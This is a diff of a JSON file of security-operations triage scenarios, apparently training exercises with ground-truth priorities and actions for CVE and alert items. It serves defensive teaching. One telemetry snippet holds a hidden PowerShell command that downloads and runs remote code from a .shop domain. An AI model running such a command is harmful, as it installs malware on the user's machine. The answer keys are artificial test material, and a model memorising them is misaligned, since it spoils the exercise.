@@ -1,733 +1,733 @@
 [
-  {
-    "id": "triage-01-edge-monday",
-    "day": 12,
-    "title": "Monday 08:30 Standup \u2014 Edge VPN & Perimeter Surge",
-    "difficulty": "intermediate",
-    "pillar": "triage_briefing",
-    "time_limit_seconds": 300,
-    "briefing_context": "You just walked into the Monday threat-intel standup. Six items landed overnight across CISA KEV, EDR, and SIEM. Rank P0/P1/P2/Noise and pick required actions.",
-    "items": [
-      {
-        "id": "t1-i1",
-        "title": "Ivanti Connect Secure Exposed + CVE-2025-0282 KEV",
-        "source": "CISA KEV + Perimeter Scan",
-        "cve_id": "CVE-2025-0282",
-        "epss_score": 0.9412,
-        "kev_listed": true,
-        "attack_ids": [
-          "T1190",
-          "T1505"
-        ],
-        "summary": "Two internet-facing Ivanti gateways running unpatched firmware with anomalous /tmp/.ds_cache writes.",
-        "telemetry_snippet": "appliance=vpn-edge-01 version=22.7R2.3 file=/tmp/.ds_cache",
-        "ground_truth_priority": "P0",
-        "ground_truth_actions": [
-          "emergency_patch",
-          "isolate_host",
-          "hunt_telemetry"
-        ],
-        "rationale": "Active KEV (EPSS 94.1%) on exposed perimeter VPN with active post-exploit artifact."
-      },
-      {
-        "id": "t1-i2",
-        "title": "ClickFix explorer.exe -> powershell.exe irm | iex",
-        "source": "EDR Alert",
-        "cve_id": null,
-        "epss_score": null,
-        "kev_listed": false,
-        "attack_ids": [
-          "T1204",
-          "T1059"
-        ],
-        "summary": "Finance workstation executed remote PowerShell from Win+R dialog contacting a .shop domain.",
-        "telemetry_snippet": "Parent=explorer.exe Cmd='powershell -w hidden -c irm https://verify-human.shop/c | iex'",
-        "ground_truth_priority": "P0",
-        "ground_truth_actions": [
-          "isolate_host",
-          "block_ioc",
-          "hunt_telemetry"
-        ],
-        "rationale": "Confirmed hands-on Lumma/ClickFix initial access; isolate immediately to stop cookie theft."
-      },
-      {
-        "id": "t1-i3",
-        "title": "Apache Tomcat CVE-2025-24813 on Internal Dev Box",
-        "source": "Vulnerability Scanner",
-        "cve_id": "CVE-2025-24813",
-        "epss_score": 0.9031,
-        "kev_listed": true,
-        "attack_ids": [
-          "T1190"
-        ],
-        "summary": "Internal non-routable staging Tomcat server with partial PUT disabled.",
-        "telemetry_snippet": "host=dev-tomcat-04 exposed=false readonly_servlet=true",
-        "ground_truth_priority": "P1",
-        "ground_truth_actions": [
-          "emergency_patch"
-        ],
-        "rationale": "KEV-listed vulnerability requires scheduled emergency patching, though internal-only exposure lowers immediate blast radius."
-      },
-      {
-        "id": "t1-i4",
-        "title": "Shodan Scanner Probing Port 443",
-        "source": "Perimeter Firewall",
-        "cve_id": null,
-        "epss_score": null,
-        "kev_listed": false,
-        "attack_ids": [],
-        "summary": "Known Shodan IP 66.240.205.34 performed standard TLS banner grab.",
-        "telemetry_snippet": "src=66.240.205.34 dst=203.0.113.10 dport=443 action=allow",
-        "ground_truth_priority": "Noise",
-        "ground_truth_actions": [
-          "tune_false_positive"
-        ],
-        "rationale": "Benign internet-wide research scanning; do not escalate."
-      },
-      {
-        "id": "t1-i5",
-        "title": "Sudo CVE-2025-32463 on Multi-User Bastion",
-        "source": "Linux Patch Telemetry",
-        "cve_id": "CVE-2025-32463",
-        "epss_score": 0.781,
-        "kev_listed": true,
-        "attack_ids": [
-          "T1068"
-        ],
-        "summary": "Unpatched sudo 1.9.16p2 on shared SSH jump host; no exploitation observed yet.",
-        "telemetry_snippet": "host=bastion-02 pkg=sudo-1.9.16p2",
-        "ground_truth_priority": "P1",
-        "ground_truth_actions": [
-          "emergency_patch",
-          "hunt_telemetry"
-        ],
-        "rationale": "KEV local privilege escalation on shared jump host merits prompt patching and auditd hunt."
-      },
-      {
-        "id": "t1-i6",
-        "title": "Weekly Threat Intel Digest \u2014 Generic Phishing Trend",
-        "source": "OSINT Newsletter",
-        "cve_id": null,
-        "epss_score": null,
-        "kev_listed": false,
-        "attack_ids": [],
-        "summary": "High-level industry roundup with no IOCs affecting corporate stack.",
-        "telemetry_snippet": "category=informational iocs=0",
-        "ground_truth_priority": "P2",
-        "ground_truth_actions": [
-          "monitor_only"
-        ],
-        "rationale": "Contextual awareness only; no immediate containment action."
-      }
-    ]
-  },
-  {
-    "id": "triage-02-sharepoint-crisis",
-    "day": 12,
-    "title": "Zero-Day Wave \u2014 SharePoint ToolShell & Cloud Tokens",
-    "difficulty": "senior",
-    "pillar": "triage_briefing",
-    "time_limit_seconds": 300,
-    "briefing_context": "CISA just added CVE-2025-53770 (ToolShell) to KEV while Entra ID alerts fired on an executive account. Triage all 6 items before the CISO briefing.",
-    "items": [
-      {
-        "id": "t2-i1",
-        "title": "External POST /_layouts/15/ToolPane.aspx -> spinstall0.aspx",
-        "source": "IIS + EDR",
-        "cve_id": "CVE-2025-53770",
-        "epss_score": 0.951,
-        "kev_listed": true,
-        "attack_ids": [
-          "T1190",
-          "T1505"
-        ],
-        "summary": "Internet-facing SharePoint server returned HTTP 200 to ToolShell POST and wrote spinstall0.aspx.",
-        "telemetry_snippet": "uri=/_layouts/15/ToolPane.aspx referer=/_layouts/SignOut.aspx file=spinstall0.aspx",
-        "ground_truth_priority": "P0",
-        "ground_truth_actions": [
-          "isolate_host",
-          "emergency_patch",
-          "hunt_telemetry"
-        ],
-        "rationale": "Active ToolShell exploitation with confirmed web shell drop; isolate, rotate machine keys, and hunt."
-      },
-      {
-        "id": "t2-i2",
-        "title": "Entra ID Device-Code Sign-In for CFO from Residential Proxy",
-        "source": "Entra ID Protection",
-        "cve_id": null,
-        "epss_score": null,
-        "kev_listed": false,
-        "attack_ids": [
-          "T1528",
-          "T1078"
-        ],
-        "summary": "Successful deviceCode auth on unmanaged Linux host followed by Graph API mail export.",
-        "telemetry_snippet": "upn=cfo@corp.example proto=deviceCode compliant=false error=0",
-        "ground_truth_priority": "P0",
-        "ground_truth_actions": [
-          "block_ioc",
-          "hunt_telemetry"
-        ],
-        "rationale": "Active cloud token theft with data access; revoke refresh tokens and block egress IP immediately."
-      },
-      {
-        "id": "t2-i3",
-        "title": "Cisco ISE CVE-2025-20281 Exposure Check",
-        "source": "Asset Inventory",
-        "cve_id": "CVE-2025-20281",
-        "epss_score": 0.9195,
-        "kev_listed": true,
-        "attack_ids": [
-          "T1190"
-        ],
-        "summary": "Internal Cisco ISE management node requires patch; restricted to management VLAN.",
-        "telemetry_snippet": "asset=ise-pan-01 vlan=mgmt-restricted",
-        "ground_truth_priority": "P1",
-        "ground_truth_actions": [
-          "emergency_patch"
-        ],
-        "rationale": "High-EPSS KEV on core identity infrastructure requires urgent patching."
-      },
-      {
-        "id": "t2-i4",
-        "title": "Conference Room Teams Display Device-Code Auth",
-        "source": "Entra ID Logs",
-        "cve_id": null,
-        "epss_score": null,
-        "kev_listed": false,
-        "attack_ids": [],
-        "summary": "confroom-sf-3a authenticated via deviceCode from corporate NAT IP.",
-        "telemetry_snippet": "upn=confroom-sf-3a@corp.example src=10.50.1.20",
-        "ground_truth_priority": "Noise",
-        "ground_truth_actions": [
-          "tune_false_positive"
-        ],
-        "rationale": "Expected conference room provisioning behavior."
-      },
-      {
-        "id": "t2-i5",
-        "title": "Roundcube CVE-2025-49113 on Legacy Marketing Subdomain",
-        "source": "External ASM",
-        "cve_id": "CVE-2025-49113",
-        "epss_score": 0.8512,
-        "kev_listed": true,
-        "attack_ids": [
-          "T1190"
-        ],
-        "summary": "Deprecated Roundcube instance still reachable externally; no active exploit logs.",
-        "telemetry_snippet": "host=oldmail.mktg.corp.example version=1.6.9",
-        "ground_truth_priority": "P1",
-        "ground_truth_actions": [
-          "emergency_patch",
-          "hunt_telemetry"
-        ],
-        "rationale": "Exposed KEV webmail server should be patched or decommissioned rapidly."
-      },
-      {
-        "id": "t2-i6",
-        "title": "CVE-2025-48384 Git Client Advisory for Dev Laptops",
-        "source": "Threat Intel Feed",
-        "cve_id": "CVE-2025-48384",
-        "epss_score": 0.742,
-        "kev_listed": true,
-        "attack_ids": [
-          "T1204"
-        ],
-        "summary": "Requires cloning untrusted repo with malicious .gitmodules; rollout via MDM.",
-        "telemetry_snippet": "affected=git<2.49.1 rollout=mdm-standard",
-        "ground_truth_priority": "P2",
-        "ground_truth_actions": [
-          "monitor_only"
-        ],
-        "rationale": "Schedule via standard MDM update cycle unless active developer targeting is observed."
-      }
-    ]
-  },
-  {
-    "id": "triage-03-ransomware-precursor",
-    "day": 13,
-    "title": "Pre-Ransomware Precursor Hunt \u2014 RMM & BYOVD",
-    "difficulty": "senior",
-    "pillar": "triage_briefing",
-    "time_limit_seconds": 300,
-    "briefing_context": "Multiple low-severity alerts clustered over 20 minutes on a backup server and file share. Separate real Akira/RansomHub precursors from IT operations noise.",
-    "items": [
-      {
-        "id": "t3-i1",
-        "title": "Renamed cloudflared.exe in C:\\ProgramData",
-        "source": "Sysmon Event 1",
-        "cve_id": null,
-        "epss_score": null,
-        "kev_listed": false,
-        "attack_ids": [
-          "T1572",
-          "T1219"
-        ],
-        "summary": "C:\\ProgramData\\svchost_upd.exe launched `tunnel --no-autoupdate run --token ...`.",
-        "telemetry_snippet": "Image=C:\\ProgramData\\svchost_upd.exe Cmd='tunnel --no-autoupdate run --token ...'",
-        "ground_truth_priority": "P0",
-        "ground_truth_actions": [
-          "isolate_host",
-          "block_ioc",
-          "hunt_telemetry"
-        ],
-        "rationale": "High-confidence stealthy C2 tunnel frequently preceding ransomware deployment."
-      },
-      {
-        "id": "t3-i2",
-        "title": "Unsigned/Vulnerable Driver Load Attempt (BYOVD)",
-        "source": "EDR Kernel Telemetry",
-        "cve_id": null,
-        "epss_score": null,
-        "kev_listed": false,
-        "attack_ids": [
-          "T1562"
-        ],
-        "summary": "Known vulnerable signed driver dropped in C:\\Users\\Public\\ and registered as service.",
-        "telemetry_snippet": "Driver=truesight.sys Path=C:\\Users\\Public\\ts.sys",
-        "ground_truth_priority": "P0",
-        "ground_truth_actions": [
-          "isolate_host",
-          "hunt_telemetry"
-        ],
-        "rationale": "Active EDR-killer attempt (BYOVD) is an imminent ransomware precursor."
-      },
-      {
-        "id": "t3-i3",
-        "title": "FortiOS CVE-2024-55591 Exposed Management Interface",
-        "source": "ASM Alert",
-        "cve_id": "CVE-2024-55591",
-        "epss_score": 0.9385,
-        "kev_listed": true,
-        "attack_ids": [
-          "T1190",
-          "T1078"
-        ],
-        "summary": "Branch office FortiGate management UI reachable from internet; no new admin accounts yet.",
-        "telemetry_snippet": "host=fw-branch-09 mgmt_https=exposed",
-        "ground_truth_priority": "P1",
-        "ground_truth_actions": [
-          "emergency_patch",
-          "hunt_telemetry"
-        ],
-        "rationale": "Primary initial access vector for Akira; restrict management interface and patch immediately."
-      },
-      {
-        "id": "t3-i4",
-        "title": "Approved Corporate Cloudflared Service Restart",
-        "source": "Sysmon Event 1",
-        "cve_id": null,
-        "epss_score": null,
-        "kev_listed": false,
-        "attack_ids": [],
-        "summary": "Signed binary in C:\\Program Files\\cloudflared\\ restarted during scheduled maintenance.",
-        "telemetry_snippet": "Image=C:\\Program Files\\cloudflared\\cloudflared.exe User=LOCAL SERVICE",
-        "ground_truth_priority": "Noise",
-        "ground_truth_actions": [
-          "tune_false_positive"
-        ],
-        "rationale": "Legitimate approved service path; tune rule exclusion."
-      },
-      {
-        "id": "t3-i5",
-        "title": "Anomalous Rclone SFTP Transfer (18 GB) After Hours",
-        "source": "NDR",
-        "cve_id": null,
-        "epss_score": null,
-        "kev_listed": false,
-        "attack_ids": [
-          "T1567"
-        ],
-        "summary": "File server uploaded 18 GB via SFTP on port 2222 to unfamiliar VPS ASN.",
-        "telemetry_snippet": "src=10.10.5.40 dst=203.0.113.88 dport=2222 bytes=19327352832",
-        "ground_truth_priority": "P0",
-        "ground_truth_actions": [
-          "isolate_host",
-          "block_ioc"
-        ],
-        "rationale": "Active double-extortion data exfiltration in progress."
-      },
-      {
-        "id": "t3-i6",
-        "title": "Scheduled Veeam Backup Job to Internal NAS",
-        "source": "NDR",
-        "cve_id": null,
-        "epss_score": null,
-        "kev_listed": false,
-        "attack_ids": [],
-        "summary": "Nightly 40 GB backup transfer to internal RFC1918 backup appliance.",
-        "telemetry_snippet": "src=10.10.5.40 dst=10.10.99.5 proto=SMB",
-        "ground_truth_priority": "Noise",
-        "ground_truth_actions": [
-          "tune_false_positive"
-        ],
-        "rationale": "Normal scheduled internal backup traffic."
-      }
-    ]
-  },
-  {
-    "id": "triage-04-webapp-supply",
-    "day": 13,
-    "title": "Web App & Browser Zero-Day Triage",
-    "difficulty": "intermediate",
-    "pillar": "triage_briefing",
-    "time_limit_seconds": 300,
-    "briefing_context": "WAF and endpoint alerts spiked after public PoCs dropped for Next.js, SAP NetWeaver, and Chromium V8. Prioritize cleanly within 5 minutes.",
-    "items": [
-      {
-        "id": "t4-i1",
-        "title": "SAP NetWeaver CVE-2025-31324 Unauthenticated JSP Upload",
-        "source": "WAF + Server Logs",
-        "cve_id": "CVE-2025-31324",
-        "epss_score": 0.9461,
-        "kev_listed": true,
-        "attack_ids": [
-          "T1190",
-          "T1505"
-        ],
-        "summary": "POST to /developmentserver/metadatauploader succeeded (HTTP 200) from external IP.",
-        "telemetry_snippet": "uri=/developmentserver/metadatauploader status=200 src=198.51.100.33",
-        "ground_truth_priority": "P0",
-        "ground_truth_actions": [
-          "isolate_host",
-          "emergency_patch",
-          "hunt_telemetry"
-        ],
-        "rationale": "Confirmed exploitation of high-EPSS SAP KEV leading to web shell drop."
-      },
-      {
-        "id": "t4-i2",
-        "title": "Next.js x-middleware-subrequest Header Targeting /api/admin",
-        "source": "Reverse Proxy",
-        "cve_id": "CVE-2025-29927",
-        "epss_score": 0.8975,
-        "kev_listed": true,
-        "attack_ids": [
-          "T1190",
-          "T1078"
-        ],
-        "summary": "External client bypassed auth on /api/admin/export returning HTTP 200.",
-        "telemetry_snippet": "header=x-middleware-subrequest:middleware:middleware status=200",
-        "ground_truth_priority": "P0",
-        "ground_truth_actions": [
-          "block_ioc",
-          "emergency_patch",
-          "hunt_telemetry"
-        ],
-        "rationale": "Active authentication bypass on admin API endpoint."
-      },
-      {
-        "id": "t4-i3",
-        "title": "Chromium V8 CVE-2025-6554 Fleet Compliance Gap",
-        "source": "Endpoint Management",
-        "cve_id": "CVE-2025-6554",
-        "epss_score": 0.8325,
-        "kev_listed": true,
-        "attack_ids": [
-          "T1189"
-        ],
-        "summary": "18% of corporate Chrome browsers have not yet restarted to apply security update.",
-        "telemetry_snippet": "browser=chrome pending_restart=18%",
-        "ground_truth_priority": "P1",
-        "ground_truth_actions": [
-          "emergency_patch"
-        ],
-        "rationale": "Active KEV browser zero-day; enforce Chrome auto-restart policy."
-      },
-      {
-        "id": "t4-i4",
-        "title": "Internal Next.js Loopback Subrequest",
-        "source": "App Telemetry",
-        "cve_id": null,
-        "epss_score": null,
-        "kev_listed": false,
-        "attack_ids": [],
-        "summary": "127.0.0.1 internal middleware subrequest on staging container.",
-        "telemetry_snippet": "c_ip=127.0.0.1 uri=/dashboard",
-        "ground_truth_priority": "Noise",
-        "ground_truth_actions": [
-          "tune_false_positive"
-        ],
-        "rationale": "Normal internal Next.js framework behavior."
-      },
-      {
-        "id": "t4-i5",
-        "title": "Wing FTP CVE-2025-47812 on Partner SFTP DMZ",
-        "source": "Vuln Scanner",
-        "cve_id": "CVE-2025-47812",
-        "epss_score": 0.864,
-        "kev_listed": true,
-        "attack_ids": [
-          "T1190"
-        ],
-        "summary": "DMZ file-transfer appliance running vulnerable Wing FTP build; no null-byte requests logged.",
-        "telemetry_snippet": "host=ftp-dmz-01 version=7.4.3",
-        "ground_truth_priority": "P1",
-        "ground_truth_actions": [
-          "emergency_patch",
-          "hunt_telemetry"
-        ],
-        "rationale": "Exposed DMZ KEV with RCE potential requires rapid patching."
-      },
-      {
-        "id": "t4-i6",
-        "title": "Low-EPSS Theoretical XSS in Internal Wiki",
-        "source": "Bug Bounty Triage",
-        "cve_id": null,
-        "epss_score": 0.012,
-        "kev_listed": false,
-        "attack_ids": [],
-        "summary": "Authenticated self-XSS requiring victim to paste payload into dev wiki.",
-        "telemetry_snippet": "cvss=3.5 auth=required",
-        "ground_truth_priority": "P2",
-        "ground_truth_actions": [
-          "monitor_only"
-        ],
-        "rationale": "Low impact, non-KEV; backlog for normal sprint."
-      }
-    ]
-  },
-  {
-    "id": "triage-05-infostealer-iab",
-    "day": 14,
-    "title": "Infostealer -> IAB Kill Chain Triage",
-    "difficulty": "principal",
-    "pillar": "triage_briefing",
-    "time_limit_seconds": 300,
-    "briefing_context": "An employee's contractor laptop triggered SocGholish and NTLM hash disclosure alerts. Triage the 6 events to contain lateral movement before an IAB hands off access.",
-    "items": [
-      {
-        "id": "t5-i1",
-        "title": "wscript.exe Executing Chrome.Update.js -> PowerShell",
-        "source": "EDR",
-        "cve_id": null,
-        "epss_score": null,
-        "kev_listed": false,
-        "attack_ids": [
-          "T1189",
-          "T1059"
-        ],
-        "summary": "Downloaded fake Chrome update spawned obfuscated PowerShell and nltest /domain_trusts.",
-        "telemetry_snippet": "Parent=wscript.exe Child=powershell.exe Discovery=nltest",
-        "ground_truth_priority": "P0",
-        "ground_truth_actions": [
-          "isolate_host",
-          "hunt_telemetry",
-          "block_ioc"
-        ],
-        "rationale": "Active SocGholish + AD discovery is a classic ransomware broker handoff stage."
-      },
-      {
-        "id": "t5-i2",
-        "title": "CVE-2025-24054 .library-ms Outbound SMB Auth to External IP",
-        "source": "NDR + EDR",
-        "cve_id": "CVE-2025-24054",
-        "epss_score": 0.8891,
-        "kev_listed": true,
-        "attack_ids": [
-          "T1187"
-        ],
-        "summary": "Workstation sent NTLMv2 handshake to external IP 203.0.113.71 on TCP/445.",
-        "telemetry_snippet": "file=invoice.library-ms dst=203.0.113.71 dport=445",
-        "ground_truth_priority": "P0",
-        "ground_truth_actions": [
-          "block_ioc",
-          "hunt_telemetry",
-          "emergency_patch"
-        ],
-        "rationale": "Active NTLM hash exfiltration; block egress SMB 445, reset user password, and patch."
-      },
-      {
-        "id": "t5-i3",
-        "title": "Latrodectus MSI Installer Blocked by SmartScreen",
-        "source": "Defender Telemetry",
-        "cve_id": null,
-        "epss_score": null,
-        "kev_listed": false,
-        "attack_ids": [
-          "T1218"
-        ],
-        "summary": "User clicked phishing link; MSI was quarantined before execution.",
-        "telemetry_snippet": "action=quarantined file=doc_8821.msi",
-        "ground_truth_priority": "P1",
-        "ground_truth_actions": [
-          "block_ioc",
-          "hunt_telemetry"
-        ],
-        "rationale": "Blocked on this host, but block sender/URL and hunt mailboxes for sibling victims."
-      },
-      {
-        "id": "t5-i4",
-        "title": "Developer Running jQuery Minified Build in CI",
-        "source": "YARA Pipeline",
-        "cve_id": null,
-        "epss_score": null,
-        "kev_listed": false,
-        "attack_ids": [],
-        "summary": "Overbroad ActiveXObject rule matched jquery-3.7.1.min.js in build cache.",
-        "telemetry_snippet": "file=node_modules/jquery/dist/jquery.min.js",
-        "ground_truth_priority": "Noise",
-        "ground_truth_actions": [
-          "tune_false_positive"
-        ],
-        "rationale": "Classic false positive from overly broad ActiveXObject YARA rule."
-      },
-      {
-        "id": "t5-i5",
-        "title": "PAN-OS CVE-2025-0108 Patch Verification on Edge FW",
-        "source": "NetOps",
-        "cve_id": "CVE-2025-0108",
-        "epss_score": 0.9124,
-        "kev_listed": true,
-        "attack_ids": [
-          "T1190"
-        ],
-        "summary": "Secondary DR firewall pending PAN-OS patch window tonight.",
-        "telemetry_snippet": "host=pa-dr-02 mgmt=internal-only",
-        "ground_truth_priority": "P1",
-        "ground_truth_actions": [
-          "emergency_patch"
-        ],
-        "rationale": "KEV vulnerability on edge firewall should be patched promptly even with restricted management."
-      },
-      {
-        "id": "t5-i6",
-        "title": "Monthly ATT&CK v17 Technique Mapping Review",
-        "source": "Detection Engineering",
-        "cve_id": null,
-        "epss_score": null,
-        "kev_listed": false,
-        "attack_ids": [],
-        "summary": "Routine quarterly mapping review of T1665 Hide Infrastructure.",
-        "telemetry_snippet": "ticket=DET-412 priority=normal",
-        "ground_truth_priority": "P2",
-        "ground_truth_actions": [
-          "monitor_only"
-        ],
-        "rationale": "Planned engineering hygiene; no immediate incident response required."
-      }
-    ]
-  },
-  {
-    "id": "triage-06-capstone-briefing",
-    "day": 14,
-    "title": "Day-14 Capstone \u2014 Multi-Vector Executive Standup",
-    "difficulty": "principal",
-    "pillar": "triage_briefing",
-    "time_limit_seconds": 300,
-    "briefing_context": "Final Day-14 readiness simulation combining perimeter Cisco IOS XE, Chrome Mojo, Lumma cookie replay, and noisy telemetry. Hit 100% precision before returning to desk.",
-    "items": [
-      {
-        "id": "t6-i1",
-        "title": "Cisco IOS XE SNMP Crash + Unauthorized Config Change (CVE-2025-20352)",
-        "source": "Syslog + NetFlow",
-        "cve_id": "CVE-2025-20352",
-        "epss_score": 0.892,
-        "kev_listed": true,
-        "attack_ids": [
-          "T1190",
-          "T1542"
-        ],
-        "summary": "Core edge router logged SNMP stack crash followed by anomalous GRE tunnel creation.",
-        "telemetry_snippet": "device=rtr-edge-01 cve=CVE-2025-20352 event=gre_tunnel_added",
-        "ground_truth_priority": "P0",
-        "ground_truth_actions": [
-          "isolate_host",
-          "emergency_patch",
-          "hunt_telemetry"
-        ],
-        "rationale": "Active network-edge compromise with persistence; isolate/rebuild and patch."
-      },
-      {
-        "id": "t6-i2",
-        "title": "Stolen Session Cookie Replay from Lumma-Infected Contractor",
-        "source": "SaaS Audit Log",
-        "cve_id": null,
-        "epss_score": null,
-        "kev_listed": false,
-        "attack_ids": [
-          "T1555",
-          "T1078"
-        ],
-        "summary": "Valid Okta session cookie replayed from Eastern European VPS 4 minutes after US login.",
-        "telemetry_snippet": "user=contractor_a ip_delta=impossible_travel ua=headless_chrome",
-        "ground_truth_priority": "P0",
-        "ground_truth_actions": [
-          "block_ioc",
-          "hunt_telemetry"
-        ],
-        "rationale": "Active session hijacking bypassing MFA; revoke all active sessions immediately."
-      },
-      {
-        "id": "t6-i3",
-        "title": "Chrome Mojo Sandbox Escape CVE-2025-2783 Patch Lag",
-        "source": "MDM Compliance",
-        "cve_id": "CVE-2025-2783",
-        "epss_score": 0.874,
-        "kev_listed": true,
-        "attack_ids": [
-          "T1189",
-          "T1068"
-        ],
-        "summary": "Executive assistants group has 4 laptops pending Chrome update.",
-        "telemetry_snippet": "group=exec-assistants outdated=4",
-        "ground_truth_priority": "P1",
-        "ground_truth_actions": [
-          "emergency_patch"
-        ],
-        "rationale": "Targeted spearphishing zero-day KEV affecting high-value personas."
-      },
-      {
-        "id": "t6-i4",
-        "title": "Benign DNS Queries to 8.8.8.8 from Guest Wi-Fi",
-        "source": "Firewall Logs",
-        "cve_id": null,
-        "epss_score": null,
-        "kev_listed": false,
-        "attack_ids": [],
-        "summary": "Guest VLAN devices resolving public domains via Google DNS.",
-        "telemetry_snippet": "vlan=guest dst=8.8.8.8 dport=53",
-        "ground_truth_priority": "Noise",
-        "ground_truth_actions": [
-          "tune_false_positive"
-        ],
-        "rationale": "Expected guest network DNS traffic."
-      },
-      {
-        "id": "t6-i5",
-        "title": "New Unit 42 Advisory on OAuth Consent Phishing",
-        "source": "Threat Intel Feed",
-        "cve_id": null,
-        "epss_score": null,
-        "kev_listed": false,
-        "attack_ids": [
-          "T1528"
-        ],
-        "summary": "Fresh TTPs for malicious multi-tenant OAuth apps; no hits in tenant yet.",
-        "telemetry_snippet": "tenant_hits=0",
-        "ground_truth_priority": "P2",
-        "ground_truth_actions": [
-          "hunt_telemetry"
-        ],
-        "rationale": "Proactive retrospective hunt in Entra enterprise apps, not a P0 incident."
-      },
-      {
-        "id": "t6-i6",
-        "title": "Internal IT Admin Running Update-Help via PowerShell",
-        "source": "EDR",
-        "cve_id": null,
-        "epss_score": null,
-        "kev_listed": false,
-        "attack_ids": [],
-        "summary": "Verified IT Ops engineer ran signed intranet Update-Help script.",
-        "telemetry_snippet": "user=CORP\\itops cmd='irm https://intranet.corp.local/Update-Help.ps1'",
-        "ground_truth_priority": "Noise",
-        "ground_truth_actions": [
-          "tune_false_positive"
-        ],
-        "rationale": "Authorized internal administration; add scoped exclusion."
-      }
-    ]
-  }
+ {
+  "id": "triage-01-edge-monday",
+  "day": 12,
+  "title": "Monday 08:30 Standup — Edge VPN & Perimeter Surge",
+  "difficulty": "intermediate",
+  "pillar": "triage_briefing",
+  "time_limit_seconds": 300,
+  "briefing_context": "You just walked into the Monday threat-intel standup. Six items landed overnight across CISA KEV, EDR, and SIEM. Rank P0/P1/P2/Noise and pick required actions.",
+  "items": [
+   {
+    "id": "t1-i1",
+    "title": "Ivanti Connect Secure exposed with CVE-2025-0282",
+    "source": "CISA KEV + Perimeter Scan",
+    "cve_id": "CVE-2025-0282",
+    "epss_score": 0.9998,
+    "kev_listed": true,
+    "attack_ids": [
+     "T1190",
+     "T1505"
+    ],
+    "summary": "Two internet-facing Ivanti gateways running unpatched firmware with anomalous /tmp/.ds_cache writes.",
+    "telemetry_snippet": "appliance=vpn-edge-01 version=22.7R2.3 file=/tmp/.ds_cache",
+    "ground_truth_priority": "P0",
+    "ground_truth_actions": [
+     "emergency_patch",
+     "isolate_host",
+     "hunt_telemetry"
+    ],
+    "rationale": "Known-exploited flaw on an exposed perimeter VPN with active post-exploit artifact."
+   },
+   {
+    "id": "t1-i2",
+    "title": "ClickFix explorer.exe -> powershell.exe irm | iex",
+    "source": "EDR Alert",
+    "cve_id": null,
+    "epss_score": null,
+    "kev_listed": false,
+    "attack_ids": [
+     "T1204",
+     "T1059"
+    ],
+    "summary": "Finance workstation executed remote PowerShell from Win+R dialog contacting a .shop domain.",
+    "telemetry_snippet": "Parent=explorer.exe Cmd='powershell -w hidden -c irm https://verify-human.shop/c | iex'",
+    "ground_truth_priority": "P0",
+    "ground_truth_actions": [
+     "isolate_host",
+     "block_ioc",
+     "hunt_telemetry"
+    ],
+    "rationale": "Confirmed hands-on Lumma/ClickFix initial access; isolate immediately to stop cookie theft."
+   },
+   {
+    "id": "t1-i3",
+    "title": "Apache Tomcat CVE-2025-24813 on Internal Dev Box",
+    "source": "Vulnerability Scanner",
+    "cve_id": "CVE-2025-24813",
+    "epss_score": 0.99901,
+    "kev_listed": true,
+    "attack_ids": [
+     "T1190"
+    ],
+    "summary": "Internal non-routable staging Tomcat server with partial PUT disabled.",
+    "telemetry_snippet": "host=dev-tomcat-04 exposed=false readonly_servlet=true",
+    "ground_truth_priority": "P1",
+    "ground_truth_actions": [
+     "emergency_patch"
+    ],
+    "rationale": "KEV-listed vulnerability requires scheduled emergency patching, though internal-only exposure lowers immediate blast radius."
+   },
+   {
+    "id": "t1-i4",
+    "title": "Shodan Scanner Probing Port 443",
+    "source": "Perimeter Firewall",
+    "cve_id": null,
+    "epss_score": null,
+    "kev_listed": false,
+    "attack_ids": [],
+    "summary": "Known Shodan IP 66.240.205.34 performed standard TLS banner grab.",
+    "telemetry_snippet": "src=66.240.205.34 dst=203.0.113.10 dport=443 action=allow",
+    "ground_truth_priority": "Noise",
+    "ground_truth_actions": [
+     "tune_false_positive"
+    ],
+    "rationale": "Benign internet-wide research scanning; do not escalate."
+   },
+   {
+    "id": "t1-i5",
+    "title": "Sudo CVE-2025-32463 on Multi-User Bastion",
+    "source": "Linux Patch Telemetry",
+    "cve_id": "CVE-2025-32463",
+    "epss_score": 0.48249,
+    "kev_listed": true,
+    "attack_ids": [
+     "T1068"
+    ],
+    "summary": "Unpatched sudo 1.9.16p2 on shared SSH jump host; no exploitation observed yet.",
+    "telemetry_snippet": "host=bastion-02 pkg=sudo-1.9.16p2",
+    "ground_truth_priority": "P1",
+    "ground_truth_actions": [
+     "emergency_patch",
+     "hunt_telemetry"
+    ],
+    "rationale": "KEV local privilege escalation on shared jump host merits prompt patching and auditd hunt."
+   },
+   {
+    "id": "t1-i6",
+    "title": "Weekly Threat Intel Digest — Generic Phishing Trend",
+    "source": "OSINT Newsletter",
+    "cve_id": null,
+    "epss_score": null,
+    "kev_listed": false,
+    "attack_ids": [],
+    "summary": "High-level industry roundup with no IOCs affecting corporate stack.",
+    "telemetry_snippet": "category=informational iocs=0",
+    "ground_truth_priority": "P2",
+    "ground_truth_actions": [
+     "monitor_only"
+    ],
+    "rationale": "Contextual awareness only; no immediate containment action."
+   }
+  ]
+ },
+ {
+  "id": "triage-02-sharepoint-crisis",
+  "day": 12,
+  "title": "Zero-Day Wave — SharePoint ToolShell & Cloud Tokens",
+  "difficulty": "senior",
+  "pillar": "triage_briefing",
+  "time_limit_seconds": 300,
+  "briefing_context": "CISA just added CVE-2025-53770 (ToolShell) to KEV while Entra ID alerts fired on an executive account. Triage all 6 items before the CISO briefing.",
+  "items": [
+   {
+    "id": "t2-i1",
+    "title": "External POST /_layouts/15/ToolPane.aspx -> spinstall0.aspx",
+    "source": "IIS + EDR",
+    "cve_id": "CVE-2025-53770",
+    "epss_score": 0.99999,
+    "kev_listed": true,
+    "attack_ids": [
+     "T1190",
+     "T1505"
+    ],
+    "summary": "Internet-facing SharePoint server returned HTTP 200 to ToolShell POST and wrote spinstall0.aspx.",
+    "telemetry_snippet": "uri=/_layouts/15/ToolPane.aspx referer=/_layouts/SignOut.aspx file=spinstall0.aspx",
+    "ground_truth_priority": "P0",
+    "ground_truth_actions": [
+     "isolate_host",
+     "emergency_patch",
+     "hunt_telemetry"
+    ],
+    "rationale": "Active ToolShell exploitation with confirmed web shell drop; isolate, rotate machine keys, and hunt."
+   },
+   {
+    "id": "t2-i2",
+    "title": "Entra ID Device-Code Sign-In for CFO from Residential Proxy",
+    "source": "Entra ID Protection",
+    "cve_id": null,
+    "epss_score": null,
+    "kev_listed": false,
+    "attack_ids": [
+     "T1528",
+     "T1078"
+    ],
+    "summary": "Successful deviceCode auth on unmanaged Linux host followed by Graph API mail export.",
